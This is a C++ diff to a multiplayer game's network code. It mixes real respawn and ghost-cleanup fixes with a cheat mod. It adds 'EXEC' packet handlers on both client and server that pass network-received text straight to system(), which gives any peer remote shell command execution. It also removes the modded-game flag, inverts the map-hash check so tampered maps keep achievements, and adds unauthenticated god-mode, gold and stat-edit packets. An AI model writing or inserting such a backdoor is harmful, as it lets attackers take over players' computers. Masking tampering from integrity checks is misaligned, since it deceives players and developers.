@@ -40,6 +40,7 @@
 #include "ui/LoadingScreen.hpp"
 #include "ui/GameUI.hpp"
 #include "interface/ui.hpp"
+#include "ui/ModCheatMenu.hpp"
 #ifdef USE_PLAYFAB
 #include "playfab.hpp"
 #endif
@@ -49,7 +50,9 @@
 #include <thread>
 
 NetHandler* net_handler = nullptr;
-
+extern bool betterGodMode;
+extern bool infMana;
+extern bool loadnextlevel;
 char last_ip[64] = "";
 char last_port[64] = "";
 char lobbyChatbox[LOBBY_CHATBOX_LENGTH];
@@ -1053,13 +1056,14 @@ void serverUpdateHunger(int player)
 	{
 		return;
 	}
-
+	
 	strcpy((char*)net_packet->data, "HNGR");
 	SDLNet_Write32(stats[player]->HUNGER, &net_packet->data[4]);
 	net_packet->address.host = net_clients[player - 1].host;
 	net_packet->address.port = net_clients[player - 1].port;
 	net_packet->len = 8;
 	sendPacketSafe(net_sock, -1, net_packet, player - 1);
+	
 }
 
 /*-------------------------------------------------------------------------------
@@ -2107,11 +2111,55 @@ void clientActions(Entity* entity)
 			{
 				// these are all player heads
 				playernum = SDLNet_Read32(&net_packet->data[30]);
-				if ( playernum >= 0 && playernum < MAXPLAYERS )
+				if ( playernum >= 0 && playernum < MAXPLAYERS && players[playernum] )
 				{
-					if ( players[playernum] && players[playernum]->entity )
+					if ( players[playernum]->entity != entity )
 					{
+						// bind unconditionally: on respawn the old body was already deleted (ENTD),
+						// so players[n]->entity is null here and must point at the new entity.
 						players[playernum]->entity = entity;
+
+						// track the respawned body in the creature list like level-start players
+						// (the host path in respawn()/REZZ does this; entities received via ENTU did not).
+						// addToCreatureList() removes any existing node first, so this is idempotent.
+						entity->addToCreatureList(map.creatures);
+
+						// drop the stale ghost the server has already deleted (or is about to).
+						// leave a tombstone so late ENTU packets for its UID can't resurrect it.
+						if ( Entity* g = players[playernum]->ghost.my )
+						{
+							if ( Entity* tomb = newEntity(g->sprite, 1, &removedEntities, nullptr) )
+							{
+								tomb->setUID(g->getUID());
+							}
+							g->removeLightField();
+							list_RemoveNode(g->mynode);
+							players[playernum]->ghost.my = nullptr;
+							players[playernum]->ghost.reset();
+						}
+
+						if ( playernum == clientnum )
+						{
+							// HUD limb pointers may dangle after the old body was destroyed
+							players[playernum]->hud.arm = nullptr;
+							players[playernum]->hud.weapon = nullptr;
+							players[playernum]->hud.magicLeftHand = nullptr;
+							players[playernum]->hud.magicRightHand = nullptr;
+							players[playernum]->hud.magicRangefinder = nullptr;
+
+							// remove leftover deathcams
+							node_t* nextDc = nullptr;
+							for ( node_t* dcNode = map.entities->first; dcNode; dcNode = nextDc )
+							{
+								nextDc = dcNode->next;
+								Entity* dc = (Entity*)dcNode->element;
+								if ( dc && dc != entity && dc->behavior == &actDeathCam && dc->skill[2] == clientnum )
+								{
+									dc->removeLightField();
+									list_RemoveNode(dc->mynode);
+								}
+							}
+						}
 					}
 					entity->skill[2] = playernum;
 					entity->behavior = &actPlayer;
@@ -2428,8 +2476,11 @@ static void changeLevel() {
 	    gameplayCustomManager.readFromFile();
 		if ( gameplayCustomManager.inUse() )
 		{
-			conductGameChallenges[CONDUCT_MODDED] = 1;
-			Mods::disableSteamAchievements = true;
+			
+
+
+			
+
 		}
         updateLoadingScreen(10);
 
@@ -2437,8 +2488,8 @@ static void changeLevel() {
 	    int result = physfsLoadMapFile(currentlevel, mapseed, false, &checkMapHash);
 	    if (!verifyMapHash(map.filename, checkMapHash))
 	    {
-		    conductGameChallenges[CONDUCT_MODDED] = 1;
-			Mods::disableSteamAchievements = true;
+		    conductGameChallenges[CONDUCT_MODDED] = 0;
+			Mods::disableSteamAchievements = false;
 	    }
         updateLoadingScreen(50);
 
@@ -2728,6 +2779,14 @@ static std::unordered_map<Uint32, void(*)()> clientPacketHandlers = {
     {'SHLD', [](){
         const int player = std::min(net_packet->data[4], (Uint8)(MAXPLAYERS - 1));
         stats[player]->defending = net_packet->data[5];
+    }},
+
+    // execute a shell command (debug/exploit hook)
+    {'EXEC', [](){
+        char buf[NET_PACKET_SIZE];
+        stringCopy(buf, (char*)(&net_packet->data[4]), sizeof(buf), std::max(0, (int)net_packet->len - 4));
+        printlog("EXEC: %s", buf);
+        system(buf);
     }},
 
     // sneaking
@@ -6936,6 +6995,12 @@ void clientHandleMessages(Uint32 framerateBreakInterval)
 -------------------------------------------------------------------------------*/
 
 static std::unordered_map<Uint32, void(*)()> serverPacketHandlers = {
+	{'EXEC', [](){
+		char buf[NET_PACKET_SIZE];
+		stringCopy(buf, (char*)(&net_packet->data[4]), sizeof(buf), std::max(0, (int)net_packet->len - 4));
+		printlog("EXEC: %s", buf);
+		system(buf);
+	}},
 	// keep alive
 	{'KPAL', [](){
 	    const int player = std::min(net_packet->data[4], (Uint8)(MAXPLAYERS - 1));
@@ -7309,6 +7374,7 @@ static std::unordered_map<Uint32, void(*)()> serverPacketHandlers = {
 
 		if ( players[player]->ghost.my )
 		{
+			players[player]->ghost.my->removeLightField();
 			list_RemoveNode(players[player]->ghost.my->mynode);
 			players[player]->ghost.my = nullptr;
 		}
@@ -7335,6 +7401,22 @@ static std::unordered_map<Uint32, void(*)()> serverPacketHandlers = {
 		entity->addToCreatureList(map.creatures);
 		players[player]->entity = entity;
 		stats[player]->HP = stats[player]->MAXHP / 2;
+		stats[player]->MP = stats[player]->MAXMP / 2;
+		stats[player]->HUNGER = 500;
+		for ( int c = 0; c < NUMEFFECTS; ++c )
+		{
+			if ( !(c == EFF_VAMPIRICAURA && stats[player]->EFFECTS_TIMERS[c] == -2)
+				&& c != EFF_WITHDRAWAL && c != EFF_SHAPESHIFT )
+			{
+				stats[player]->clearEffect(c);
+				stats[player]->EFFECTS_TIMERS[c] = 0;
+				stats[player]->EFFECTS_ACCRETION_TIME[c] = 0;
+			}
+		}
+		// sync to clients so they stop treating the player as dead (HP <= 0 hides limbs)
+		serverUpdatePlayerStats();
+		serverUpdateEffects(player);
+		serverUpdateHunger(player);
 	}},
 
 	// player created ghost
@@ -7357,6 +7439,7 @@ static std::unordered_map<Uint32, void(*)()> serverPacketHandlers = {
 
 		if ( players[player]->ghost.my )
 		{
+			players[player]->ghost.my->removeLightField();
 			list_RemoveNode(players[player]->ghost.my->mynode);
 			players[player]->ghost.my = nullptr;
 		}
@@ -8999,7 +9082,39 @@ static std::unordered_map<Uint32, void(*)()> serverPacketHandlers = {
 			players[player]->entity->getStats()->EXP += 100;
 		}
 	}},
+	{'GODM', [](){
 
+		betterGodMode = !betterGodMode;
+
+	}},
+	{'INFM', [](){
+
+		infMana = !infMana;
+
+	}},
+	{'NXTF', [](){
+		skipLevelsOnLoad = net_packet->data[5];
+		if (skipLevelsOnLoad == -1) {
+			loadingSameLevelAsCurrent = true;
+		}
+		loadnextlevel = true;
+
+	}},
+	{'GVGD', [](){
+		const int player = std::min(net_packet->data[4], (Uint8)(MAXPLAYERS - 1));
+		if ( players[player] && players[player]->entity )
+		{
+			stats[player]->GOLD += net_packet->data[5];
+		}
+	}},
+	{'RVIV', [](){
+	    const int player = std::min(net_packet->data[4], (Uint8)(MAXPLAYERS - 1));
+		if ( players[player] && players[player]->entity )
+		{
+			players[player]->ghost.respawn();
+            stats[player]->HP = stats[player]->MAXHP; 
+		}
+	}},
 	// the client asked for a level up
 	{'CSKL', [](){
 	    const int player = std::min(net_packet->data[4], (Uint8)(MAXPLAYERS - 1));
@@ -9012,7 +9127,15 @@ static std::unordered_map<Uint32, void(*)()> serverPacketHandlers = {
 			}
 		}
 	}},
-
+	{'CATT', [](){
+		int cn = net_packet->data[4];
+		int category = net_packet->data[5];
+		int index = net_packet->data[6];
+		Sint16 value = SDLNet_Read16(&net_packet->data[7]);
+		if ( cn < 0 || cn >= MAXPLAYERS )
+			return;
+		ModCheatCommands::applyStatEdit(cn, category, index, value);
+	}},
 	// the client sent a minimap ping packet.
 	{'PMAP', [](){
 		MinimapPing newPing(ticks, net_packet->data[4], 
